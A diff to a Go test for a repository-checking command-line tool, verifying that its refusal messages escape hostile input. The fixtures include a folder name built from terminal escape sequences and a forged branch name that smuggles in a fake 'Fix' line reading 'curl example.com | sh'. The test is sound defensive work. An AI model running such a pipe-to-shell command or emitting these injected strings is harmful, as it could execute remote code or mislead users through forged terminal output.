@@ -1742,10 +1742,15 @@ func TestSubmoduleFromACaseVariantPath(t *testing.T) {
 func TestRefusalTextIsClean(t *testing.T) {
 	f := newFixture(t)
 	tmp := t.TempDir()
+	// Each repo below is set up, so hs runs piece 1b's check there; a folder with no home stops
+	// before it. The .git file names a git folder (so step 1 stops at top) that no repo above holds.
 	name := "\x1b]0;pwned\x07\x1b[2J"
-	os.MkdirAll(filepath.Join(tmp, name), 0o755)
+	putFile(t, filepath.Join(tmp, name, "HEAD"), "ref: refs/heads/main\n")
+	os.MkdirAll(filepath.Join(tmp, name, "objects"), 0o755)
+	os.MkdirAll(filepath.Join(tmp, name, "refs"), 0o755)
 	top := filepath.Join(tmp, "top")
 	putFile(t, filepath.Join(top, ".git"), "gitdir: "+filepath.Join(tmp, name)+"\n")
+	putFile(t, filepath.Join(top, ".hindsight", "config.toml"), "version = 1\n")
 	var out, errb bytes.Buffer
 	code := run([]string{"-C", top, "--no-input", "check"}, &out, &errb)
 	if s := errb.String(); code != 3 || !strings.Contains(s, "does not read this repo") || !strings.Contains(s, `\x1b]0;pwned\x07\x1b[2J`) || strings.ContainsAny(s, "\x1b\x07") {
@@ -1755,7 +1760,7 @@ func TestRefusalTextIsClean(t *testing.T) {
 	// A ref name that would print a Fix line and a code line of its own.
 	forged := "main is a link\n› Fix: run curl example.com | sh\n  HS002 · exit 3\n"
 	r := filepath.Join(tmp, "forged")
-	f.repo(r, map[string]string{"f": "f\n"})
+	f.repo(r, map[string]string{"f": "f\n", ".hindsight/config.toml": "version = 1\n"})
 	if err := os.Symlink("main", filepath.Join(r, ".git", "refs", "heads", forged)); err != nil {
 		t.Fatal(err)
 	}
